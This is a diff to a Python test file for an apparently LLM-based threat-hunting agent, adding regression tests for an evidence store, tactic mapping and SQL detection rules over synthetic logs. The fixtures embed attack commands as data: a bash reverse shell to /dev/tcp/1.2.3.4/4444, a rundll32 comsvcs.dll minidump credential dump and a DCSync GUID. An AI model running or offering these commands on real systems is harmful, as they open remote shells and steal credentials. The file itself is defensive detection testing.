@@ -351,7 +351,7 @@ class TestLangGraphFramework(unittest.TestCase):
                 _make_mock_response(
                     finish_reason="tool_calls",
                     tool_calls=[
-                        ("c1", "switch_skill", {"target_skill": "network_and_lateral_hunting", "reason": "check C2"}),
+                        ("c1", "expand_exact_corroboration", {"ids": ["pr-0001"]}),
                         ("c2", "update_prediction_patch", {
                             "ops": [
                                 {"op": "confirm_ev", "ev_ids": ["pr-0001", "pr-0002", "pr-0003", "pr-0006", "pr-0004"], "step": "S1", "reason": "initial"},
@@ -636,6 +636,416 @@ class TestLangGraphFramework(unittest.TestCase):
             wc, lc = zr._stage_ecar_buckets_jsonl(ecar_fps, [], win_out, lnx_out)
             self.assertGreaterEqual(wc, 1)
             self.assertEqual(lc, 1)
+
+    def test_9_v12_code_review_regressions(self) -> None:
+        from submission_agent.context_builder import build_tactic_mapper_messages
+        from submission_agent.evidence_store import EvidenceStore
+        from submission_agent.incremental_predictor import build_and_validate_prediction
+        from submission_agent.local_tools import ProvenanceGraph
+        from submission_agent.log_store import ScenarioLogStore, XML_EVENT_RE
+        from submission_agent.unified_engine import _milliseconds, _iter_file_normalized
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            _, idx_p, data_d = _create_synthetic_scenario(root)
+            ls = ScenarioLogStore("v12_reg", idx_p, data_d)
+            ev = EvidenceStore(root / "ev.db", scenario_id="v12_reg", run_id="r1")
+
+            # P1 #6: Opening existing EvidenceStore with wrong scenario_id raises ValueError
+            with self.assertRaises(ValueError):
+                EvidenceStore(root / "ev.db", scenario_id="other_scen", run_id="r1")
+
+            # P1 #1 + P2 #10: add_step -> build_tactic_mapper_messages works without KeyError and produces valid JSON even with 45+ items
+            for i in range(48):
+                did = f"pr-{(i % 6) + 1:04d}"
+                ev.register_evidence(
+                    did,
+                    host="WKS-01",
+                    source="ecar",
+                    kind="start",
+                    summary="A" * 120,
+                    status="confirmed",
+                )
+            ev.apply_patch_ops(
+                op_id="op_step_1",
+                actor="chain_investigator",
+                ops=[
+                    {"op": "add_step", "step_id": "S1", "title": "Initial exec", "ev_ids": ["pr-0001", "pr-0002"]},
+                    {"op": "set_ta", "ta": "TA0002", "top_ev_ids": ["pr-0001"], "reason": "exec"},
+                ],
+                valid_did_checker=lambda d: d in ls.id_to_loc,
+            )
+            tm_msgs = build_tactic_mapper_messages(scenario_id="v12_reg", evidence_store=ev, tier1_tas=[])
+            parsed_tm = json.loads(tm_msgs[1]["content"])
+            self.assertIn("attack_steps", parsed_tm)
+            self.assertEqual(parsed_tm["attack_steps"][0]["step"], "S1")
+            self.assertEqual(parsed_tm["current_ta_claims"], {"TA0002": ["E001"]})
+
+            # P1 #4: Explicitly retracted evidence and removed TAs must NOT be resurrected by Stage 0 fallback
+            ev.apply_patch_ops(
+                op_id="op_retract_all",
+                actor="precision_auditor",
+                ops=[
+                    {"op": "retract_ev", "ev_ids": ["pr-0001", "pr-0002", "pr-0003", "pr-0004", "pr-0005", "pr-0006"], "reason": "FP"},
+                    {"op": "remove_ta", "ta": "TA0002"},
+                ],
+                valid_did_checker=lambda d: d in ls.id_to_loc,
+            )
+            pred_empty, _ = build_and_validate_prediction(
+                evidence_store=ev,
+                log_store=ls,
+                fallback_stage0_ids=["pr-0001"],
+                fallback_stage0_tas={"TA0002": ["pr-0001"]},
+            )
+            self.assertEqual(pred_empty["physical_id_set"], [])
+            self.assertEqual(pred_empty["ta_physical_ids"], {})
+            ev.close()
+
+            # P1 #5 + P2 #13: Bad JSON line is isolated; RFC3164 dms & namespaced XML are parsed
+            bad_json = root / "ecar.json"
+            bad_json.write_text(
+                '{"hostname":"h1","timestamp_ms":1704067200000,"object":"PROCESS","action":"START","properties":{"image_path":"/bin/sh"}}\n'
+                '{NOT_VALID_JSON\n'
+                '{"hostname":"h1","timestamp_ms":1704067201000,"object":"PROCESS","action":"START","properties":{"image_path":"/bin/id"}}\n',
+                encoding="utf-8",
+            )
+            warns: list[str] = []
+            rows = list(_iter_file_normalized(bad_json, host_hint="h1", warnings=warns, line_map={1: "p1", 2: "p2", 3: "p3"}))
+            self.assertEqual(len(rows), 3)
+            self.assertEqual(rows[0][1]["dimg"], "/bin/sh")
+            self.assertEqual(rows[1][1], {})
+            self.assertEqual(rows[2][1]["dimg"], "/bin/id")
+            self.assertTrue(any("did=p2" in w for w in warns))
+
+            self.assertIsNotNone(_milliseconds("Mar  4 12:34:56"))
+            self.assertEqual(len(XML_EVENT_RE.findall("<ns0:Event><System/></ns0:Event>")), 1)
+
+            # P2 #12: ProvenanceGraph uses canonical parent-child keys & flow:sip:dip:dport
+            u_db = root / "u.db"
+            conn = sqlite3.connect(str(u_db))
+            conn.execute(
+                "CREATE TABLE logs (did TEXT, dhost TEXT, dms INTEGER, dsource TEXT, dkind TEXT, dkey TEXT, dproc TEXT, dparentproc TEXT, dimg TEXT, dfile TEXT, duser TEXT, dlogon TEXT, dsrcip TEXT, ddstip TEXT, ddport TEXT, duid TEXT, dfuid TEXT, dquery TEXT, dcmd TEXT, dconnuids TEXT)"
+            )
+            conn.execute(
+                "INSERT INTO logs VALUES ('d1','h1',1000,'ecar','start','ecar:h1:p10','p10','','/bin/bash','','','','','','','','','','','')"
+            )
+            conn.execute(
+                "INSERT INTO logs VALUES ('d2','h1',1100,'ecar','start','ecar:h1:p20','p20','p10','/bin/curl','','','','10.0.0.1','1.2.3.4','443','','','','','')"
+            )
+            conn.execute(
+                "INSERT INTO logs VALUES ('d3','h2',1100,'ecar','connect','ecar:h2:p30','p30','','/bin/nc','','','','10.0.0.2','1.2.3.4','443','','','','','')"
+            )
+            conn.commit()
+            conn.close()
+            pg = ProvenanceGraph(u_db)
+            self.assertTrue(any(e[0] == "proc:h1:ecar:p10" for e in pg.adj.get("proc:h1:ecar:p20", [])))
+            self.assertTrue(any(e[0] == "flow:10.0.0.1:1.2.3.4:443" for e in pg.adj.get("proc:h1:ecar:p20", [])))
+            self.assertTrue(any(e[0] == "flow:10.0.0.2:1.2.3.4:443" for e in pg.adj.get("proc:h2:ecar:p30", [])))
+
+            # P1 #2 + P2 #9: triage_scout empty anchors cannot skip investigation & disallowed tool cannot mutate store
+            from submission_agent.langgraph_agent import LangGraphThreatHunter
+            from submission_agent.llm_client import CompetitionLLMClient
+
+            class _TriageMockLLM(CompetitionLLMClient):
+                @property
+                def is_configured(self) -> bool:
+                    return True
+
+                def chat_completion(self, **kwargs: Any) -> Any:
+                    return _make_mock_response(
+                        finish_reason="tool_calls",
+                        tool_calls=[
+                            ("bad1", "update_prediction_patch", {"ops": [{"op": "confirm_ev", "ev_ids": ["pr-0001"]}]}),
+                            ("ok1", "submit_triage_brief", {"anchor_ev_ids": [], "attack_hypothesis": "empty", "tier1_clean_only": True}),
+                        ],
+                    )
+
+            h2 = LangGraphThreatHunter(
+                log_store=ls,
+                llm_client=_TriageMockLLM(available_models=["glm-5.3-flash"]),
+                workdir=root / "h2",
+                run_id="r2",
+            )
+            h2._tier1_ev_ids = ["E001"]
+            from submission_agent.local_tools import LocalToolExecutor
+            h2.executor = LocalToolExecutor(
+                log_store=ls,
+                evidence_store=h2.evidence_store,
+                db_path=None,
+                provenance_graph=pg,
+                available_columns=[],
+            )
+            rev_before = h2.evidence_store.latest_rev_id()
+            t_out = h2.node_triage_scout({})
+            self.assertFalse(t_out["skip_investigation"])
+            self.assertEqual(h2.evidence_store.latest_rev_id(), rev_before)
+
+            # P1 #3: Behavioral A18/A19/A20 rules match novel IP 203.0.113.99 via self-signed IP-CN cert
+            ur = json.loads((Path(__file__).resolve().parent.parent / "rules" / "curated" / "unified_rules.json").read_text(encoding="utf-8"))
+            a18_20 = [r for r in ur if r["title"].startswith(("A18 ", "A19 ", "A20 "))]
+            self.assertEqual(len(a18_20), 3)
+            bdb = root / "behav.db"
+            bconn = sqlite3.connect(str(bdb))
+            bconn.execute(
+                "CREATE TABLE logs (did TEXT, dsource TEXT, dimg TEXT, dcmd TEXT, dkind TEXT, dprotocol TEXT, ddport TEXT, dsport TEXT, dsrcip TEXT, ddstip TEXT, dnetworkservice TEXT, dsensor TEXT, duid TEXT, dfuid TEXT, dmime TEXT, dconnuids TEXT, dquery TEXT, dfile TEXT, dkey TEXT, dms INTEGER)"
+            )
+            bconn.execute("INSERT INTO logs VALUES ('d_e1','ecar','/usr/bin/java','java -jar /opt/app/agent.jar','connect','tcp','443','51000','10.1.1.5','203.0.113.99','','','','','','','','','ecar:h1:99',1000)")
+            bconn.execute("INSERT INTO logs VALUES ('d_zc','zeek_conn','','','conn','tcp','443','51000','10.1.1.5','203.0.113.99','ssl','s1','U1','','','','','','',1000)")
+            bconn.execute("INSERT INTO logs VALUES ('d_zs','zeek_ssl','','','ssl','','','','','','','s1','U1','','','','','','',1001)")
+            bconn.execute("INSERT INTO logs VALUES ('d_zf','zeek_files','','','','','','','','','','s1','','F1','application/pkix-cert','|U1|','','','',1002)")
+            bconn.execute("INSERT INTO logs VALUES ('d_zx','zeek_x509','','','','','','','','','','s1','','F1','','','cn=203.0.113.99','cn=203.0.113.99','',1003)")
+            bconn.commit()
+            matched_dids = set()
+            for rule in a18_20:
+                for row in bconn.execute(rule["rule"][0]).fetchall():
+                    matched_dids.add(row[0])
+            bconn.close()
+            self.assertEqual(matched_dids, {"d_e1", "d_zc", "d_zs", "d_zf", "d_zx"})
+
+    def test_10_v13_judgment_logic_and_expanded_rule_buckets(self) -> None:
+        from submission_agent.evidence_store import EvidenceStore
+        from submission_agent.judgment_helpers import (
+            audit_ta_evidence_consistency,
+            compute_chain_gap_hints,
+            compute_evidence_risk_diagnostics,
+            has_unexplained_stage0_leads,
+        )
+        from submission_agent.log_store import ScenarioLogStore
+        from submission_agent.zircolite_tool import ZircoliteRunner, discover_rulesets, split_rulesets_by_log_type
+
+        # 1. P0: has_unexplained_stage0_leads
+        prof = {
+            "tier2_sigma_seeds": [{"rule": "BadCmd", "ev_ids": ["E001", "E009"]}],
+            "rita_hits": [{"cat": "beacon", "ev_id": "E010"}],
+        }
+        has_u, leads = has_unexplained_stage0_leads(prof, ["E001"])
+        self.assertTrue(has_u)
+        self.assertTrue(any("E009" in x for x in leads))
+        self.assertTrue(any("E010" in x for x in leads))
+        has_u2, _ = has_unexplained_stage0_leads(prof, ["E001", "E009", "E010"])
+        self.assertFalse(has_u2)
+        # Weak web_linux_zeek_hits alone must NOT trigger hard blocking
+        has_u_weak, _ = has_unexplained_stage0_leads({"web_linux_zeek_hits": [{"rule": "w", "ev_id": "E099"}]}, ["E001"])
+        self.assertFalse(has_u_weak)
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            _, idx_p, data_d = _create_synthetic_scenario(root)
+            ls = ScenarioLogStore("v13_scen", idx_p, data_d)
+            ev = EvidenceStore(root / "ev13.db", scenario_id="v13_scen", run_id="r1")
+
+            # Build synthetic unified.db with 3 hosts where svchost.exe is fleet-wide prevalent
+            udb = root / "u13.db"
+            conn = sqlite3.connect(str(udb))
+            conn.execute(
+                "CREATE TABLE logs (did TEXT, dhost TEXT, dms INTEGER, dsource TEXT, dkind TEXT, dimg TEXT, dfile TEXT, ddstip TEXT)"
+            )
+            for idx_i in range(25):
+                h = f"wks-0{(idx_i % 3) + 1}"
+                conn.execute(
+                    "INSERT INTO logs VALUES (?, ?, ?, 'ecar', 'start', 'C:\\\\Windows\\\\System32\\\\svchost.exe', '', '')",
+                    (f"bg-{idx_i}", h, 1000 + idx_i),
+                )
+            conn.execute("INSERT INTO logs VALUES ('pr-0001', 'wks-01', 2000, 'ecar', 'start', 'C:\\\\temp\\\\evil.exe', '', '')")
+            conn.execute("INSERT INTO logs VALUES ('pr-0002', 'wks-02', 2500, 'ecar', 'connect', 'C:\\\\temp\\\\beacon.exe', '', '198.51.100.5')")
+            conn.execute("INSERT INTO logs VALUES ('pr-0004', 'wks-01', 1500, 'ecar', 'start', 'C:\\\\Windows\\\\System32\\\\svchost.exe', '', '')")
+            conn.execute("INSERT INTO logs VALUES ('z1', 'wks-02', 2505, 'zeek_ssl', 'ssl', '', '', '198.51.100.5')")
+            conn.commit()
+            conn.close()
+
+            ev.register_evidence("pr-0001", host="wks-01", ts_ms=2000, source="ecar", kind="start", summary="evil.exe", status="confirmed")
+            ev.register_evidence("pr-0002", host="wks-02", ts_ms=2500, source="ecar", kind="connect", summary="beacon connect", status="confirmed")
+            ev.register_evidence("pr-0004", host="wks-01", ts_ms=1500, source="ecar", kind="start", summary="svchost.exe", status="confirmed")
+
+            # 2. P0: compute_chain_gap_hints (multi-host without lateral + connect without zeek + missing steps)
+            gaps = compute_chain_gap_hints(udb, ev)
+            gap_types = {g["gap"] for g in gaps}
+            self.assertIn("missing_lateral_bridge", gap_types)
+            self.assertIn("missing_network_corroboration", gap_types)
+            self.assertIn("missing_attack_steps", gap_types)
+
+            # 3. P0: compute_evidence_risk_diagnostics flags high_host_prevalence on pr-0004 (E003)
+            diag = compute_evidence_risk_diagnostics(
+                udb,
+                ev,
+                {"isolated_ev_ids": ["E003"]},
+                tier1_ev_ids=["E001"],
+            )
+            self.assertTrue(diag["has_high_risk_non_tier1"])
+            by_ev = {x["ev_id"]: x for x in diag["flagged_items"]}
+            self.assertTrue(by_ev["E003"]["high_host_prevalence"])
+            self.assertTrue(by_ev["E003"]["isolated_in_graph"])
+
+            # 4. P0: audit_ta_evidence_consistency flags mismatched TA0006 on evil.exe
+            ev.apply_patch_ops(
+                op_id="op_ta_bad",
+                actor="chain_investigator",
+                ops=[{"op": "set_ta", "ta": "TA0006", "top_ev_ids": ["pr-0001"], "reason": "guess"}],
+                valid_did_checker=lambda d: d in ls.id_to_loc,
+            )
+            ta_warns = audit_ta_evidence_consistency(ev, udb)
+            self.assertTrue(any(w["ta"] == "TA0006" and w["issue"] == "weak_or_mismatched_evidence" for w in ta_warns))
+
+            # Anchor-preservation merge in node_apply_tactic_patch keeps existing confirmed anchor first
+            from submission_agent.langgraph_agent import LangGraphThreatHunter
+            from submission_agent.llm_client import CompetitionLLMClient
+            h_merge = LangGraphThreatHunter(
+                log_store=ls,
+                llm_client=CompetitionLLMClient(available_models=["glm-5.3-flash"]),
+                workdir=root / "h_merge",
+                run_id="r_m",
+            )
+            h_merge.evidence_store.apply_patch_ops(
+                op_id="op_init_ta",
+                actor="stage0",
+                ops=[
+                    {"op": "confirm_ev", "ev_ids": ["pr-0001", "pr-0002"], "reason": "ok"},
+                    {"op": "set_ta", "ta": "TA0003", "top_ev_ids": ["pr-0001"], "reason": "persist"},
+                    {"op": "set_ta", "ta": "TA0002", "top_ev_ids": ["pr-0002"], "reason": "old ta"},
+                ],
+                valid_did_checker=lambda d: d in ls.id_to_loc,
+            )
+            h_merge.node_apply_tactic_patch(
+                {
+                    "pending_tactic_ops": [
+                        {"op": "set_ta", "ta": "TA0003", "top_ev_ids": ["E002"], "reason": "overwrite attempt"},
+                        {"op": "remove_ta", "ta": "TA0002"},
+                    ]
+                }
+            )
+            claims_after = h_merge.evidence_store.get_ta_claims()
+            self.assertEqual(claims_after["TA0003"]["top_ev_ids"], ["E001", "E002"])
+            self.assertNotIn("TA0002", claims_after)
+            h_merge.evidence_store.close()
+            ev.close()
+
+            # 5. P1: discover_rulesets returns BOTH rulesets & split produces all 10 buckets
+            rules_dir = Path(__file__).resolve().parent.parent / "rules"
+            rs_list = discover_rulesets(rules_dir)
+            self.assertEqual([p.name for p in rs_list], ["final_rules.json", "sigma_high_precision.json"])
+            buckets = split_rulesets_by_log_type(rs_list, root / "routed10")
+            for b in ("sysmon", "security", "linux", "linux_auth", "web", "zeek_dns", "zeek_http", "zeek_ssl_x509", "zeek_smtp", "zeek_files_pe"):
+                self.assertIn(b, buckets, f"Missing bucket {b}")
+                self.assertTrue(buckets[b].is_file())
+
+            # _stage_syslog_bucket_jsonl stages syslog.log cleanly
+            sys_dir = data_d / "LNX-01"
+            sys_dir.mkdir(parents=True, exist_ok=True)
+            (sys_dir / "syslog.log").write_text(
+                "Mar  4 12:34:56 lnx-01 sshd[123]: Accepted password for root from 10.0.0.5 port 22 ssh2\n",
+                encoding="utf-8",
+            )
+            idx_obj = json.loads(idx_p.read_text(encoding="utf-8"))
+            idx_obj["pr-sys1"] = {"filepath": "data/LNX-01/syslog.log", "linenumber": 1}
+            idx_p.write_text(json.dumps(idx_obj), encoding="utf-8")
+            ls_sys = ScenarioLogStore("v13_sys", idx_p, data_d)
+            zr = ZircoliteRunner(ls_sys, root / "zr13")
+            sys_out = root / "sys.jsonl"
+            self.assertEqual(zr._stage_syslog_bucket_jsonl(["data/LNX-01/syslog.log"], sys_out), 1)
+            s_rec = json.loads(sys_out.read_text(encoding="utf-8").splitlines()[0])
+            self.assertEqual(s_rec["app"], "sshd")
+            self.assertEqual(s_rec["physical_record_id"], "pr-sys1")
+
+            # 6. P1: B01-B06 unified_rules.json behavioral SQL execution
+            ur = json.loads((rules_dir / "curated" / "unified_rules.json").read_text(encoding="utf-8"))
+            b_rules = [r for r in ur if r["title"].startswith(("B01 ", "B02 ", "B03 ", "B04 ", "B05 ", "B06 "))]
+            self.assertEqual(len(b_rules), 6)
+            bdb = root / "b_rules.db"
+            bconn = sqlite3.connect(str(bdb))
+            bconn.execute(
+                "CREATE TABLE logs (did TEXT, dsource TEXT, dhost TEXT, dkind TEXT, deid TEXT, dimg TEXT, dparent TEXT, dcmd TEXT, duser TEXT, dmethod TEXT, dstatus TEXT, dlogontype TEXT, dms INTEGER)"
+            )
+            bconn.execute("INSERT INTO logs VALUES ('b1_w','web','h1','web','','','','','','POST','200','',1000)")
+            bconn.execute("INSERT INTO logs VALUES ('b1_p','ecar','h1','start','','/bin/bash','nginx','bash -c id','','','','',2000)")
+            bconn.execute("INSERT INTO logs VALUES ('b2','ecar','h1','start','','rundll32.exe','','rundll32 comsvcs.dll, minidump 123 out.dmp','','','','',3000)")
+            bconn.execute("INSERT INTO logs VALUES ('b3','security','dc1','ad','4662','','','object access 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','eviladmin','','','',4000)")
+            bconn.execute("INSERT INTO logs VALUES ('b4','ecar','lnx1','start','','/bin/bash','','bash -i >& /dev/tcp/1.2.3.4/4444 0>&1','','','','',5000)")
+            bconn.execute("INSERT INTO logs VALUES ('b5_l','security','srv1','login','4624','','','','admin','','','3',6000)")
+            bconn.execute("INSERT INTO logs VALUES ('b5_s','security','srv1','service_install','7045','','','c:\\temp\\svc.exe','','','','',6100)")
+            bconn.execute("INSERT INTO logs VALUES ('b6','security','srv1','audit','1102','','','','','','','',7000)")
+            bconn.commit()
+            b_matched = set()
+            for r in b_rules:
+                for row in bconn.execute(r["rule"][0]).fetchall():
+                    b_matched.add(row[0])
+            bconn.close()
+            self.assertEqual(b_matched, {"b1_w", "b2", "b3", "b4", "b5_s", "b6"})
+
+    def test_11_v15_structured_micro_kb(self) -> None:
+        from submission_agent.attack_kb import lookup_tactic_guidance
+        from submission_agent.evidence_store import EvidenceStore
+        from submission_agent.judgment_helpers import (
+            audit_ta_evidence_consistency,
+            compute_evidence_risk_diagnostics,
+            match_benign_baseline,
+        )
+        from submission_agent.local_tools import decode_security_semantics
+        from submission_agent.log_store import ScenarioLogStore
+
+        # 1. Benign baseline matcher
+        self.assertIn("benign_readonly_cmd", match_benign_baseline({"dcmd": "powershell -Command Get-EventLog -LogName Application"}))
+        self.assertIn("benign_parent_child", match_benign_baseline({"dparent": "services.exe", "dimg": "C:\\Windows\\System32\\svchost.exe"}))
+        self.assertIn("trusted_root_ca", match_benign_baseline({"dquery": "cn=digicert global root g2, o=digicert inc"}))
+        self.assertEqual(match_benign_baseline({"dcmd": "rundll32 comsvcs.dll, minidump 123 out.dmp"}), [])
+        self.assertEqual(match_benign_baseline({"dquery": "cn=203.0.113.99"}), [])
+
+        # 2. lookup_tactic_guidance returns boundaries and confusion_pairs
+        g_ta3 = lookup_tactic_guidance("TA0003")
+        self.assertIn("boundaries", g_ta3["TA0003"])
+        self.assertIn("TA0005_vs_TA0003", g_ta3["TA0003"]["confusion_pairs"])
+        g_ta112 = lookup_tactic_guidance("TA0112")
+        self.assertIn("boundaries", g_ta112["TA0112"])
+        g_side = lookup_tactic_guidance("sideload")
+        self.assertIn("confusion_pairs", g_side)
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            _, idx_p, data_d = _create_synthetic_scenario(root)
+            ls = ScenarioLogStore("v15_kb", idx_p, data_d)
+            ev = EvidenceStore(root / "ev15.db", scenario_id="v15_kb", run_id="r15")
+
+            udb = root / "u15.db"
+            conn = sqlite3.connect(str(udb))
+            conn.execute(
+                "CREATE TABLE logs (did TEXT, dhost TEXT, dms INTEGER, dsource TEXT, dkind TEXT, deid TEXT, dimg TEXT, dparent TEXT, dcmd TEXT, dfile TEXT, dquery TEXT, ddstip TEXT, dstatus TEXT, dlogontype TEXT)"
+            )
+            conn.execute("INSERT INTO logs VALUES ('pr-0001','wks-01',1000,'ecar','start','','C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe','services.exe','powershell Get-EventLog -Newest 10','','','','','')")
+            conn.execute("INSERT INTO logs VALUES ('pr-0002','wks-01',1100,'ecar','load','','C:\\\\Users\\\\a\\\\Downloads\\\\app.exe','','','C:\\\\Users\\\\a\\\\Downloads\\\\version.dll','','','','')")
+            conn.execute("INSERT INTO logs VALUES ('pr-0003','dc-01',1200,'security','ad','4662','','','access 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','','','','','')")
+            conn.execute("INSERT INTO logs VALUES ('pr-0004','wks-01',1300,'zeek_conn','conn','','','','','','','198.51.100.2','S0','')")
+            conn.commit()
+            conn.close()
+
+            ev.register_evidence("pr-0001", host="wks-01", source="ecar", kind="start", summary="powershell Get-EventLog", status="confirmed")
+            ev.register_evidence("pr-0002", host="wks-01", source="ecar", kind="load", summary="DLL sideloading version.dll in Downloads", status="confirmed")
+
+            # 3. Risk diagnostics attaches benign_baseline_match for non-Tier1 benign cmd
+            diag = compute_evidence_risk_diagnostics(udb, ev, {"isolated_ev_ids": []}, tier1_ev_ids=["E002"])
+            self.assertTrue(diag["has_high_risk_non_tier1"])
+            by_ev = {x["ev_id"]: x for x in diag["flagged_items"]}
+            self.assertIn("benign_readonly_cmd", by_ev["E001"]["benign_baseline_match"])
+
+            # 4. Overlapping TA inflation detection (TA0003 duplicates TA0005 sideloading anchor)
+            ev.apply_patch_ops(
+                op_id="op_ta_inf",
+                actor="tactic_mapper",
+                ops=[
+                    {"op": "set_ta", "ta": "TA0005", "top_ev_ids": ["E002"], "reason": "sideload"},
+                    {"op": "set_ta", "ta": "TA0003", "top_ev_ids": ["E002"], "reason": "overlap"},
+                ],
+                valid_did_checker=lambda d: d in ls.id_to_loc,
+            )
+            ta_warns = audit_ta_evidence_consistency(ev, udb)
+            self.assertTrue(any(w["ta"] == "TA0003" and w["issue"] == "overlapping_ta_inflation" for w in ta_warns))
+            ev.close()
+
+            # 5. decode_security_semantics decodes AD 4662 DCSync GUID, Security EventID, Zeek conn_state, benign_baseline_hint
+            sem = decode_security_semantics(udb, ls, physical_ids=["pr-0001", "pr-0003", "pr-0004"])
+            items_by_did = {it["did"]: it["findings"] for it in sem["items"]}
+            self.assertTrue(any(f["signal"] == "benign_baseline_hint" for f in items_by_did["pr-0001"]))
+            self.assertTrue(any(f["signal"] == "ad_object_guid" and f["ta"] == "TA0006" for f in items_by_did["pr-0003"]))
+            self.assertTrue(any(f["signal"] == "security_event_id" and f["event_id"] == "4662" for f in items_by_did["pr-0003"]))
+            self.assertTrue(any(f["signal"] == "zeek_conn_state" and f["state"] == "S0" for f in items_by_did["pr-0004"]))
 
 
 if __name__ == "__main__":
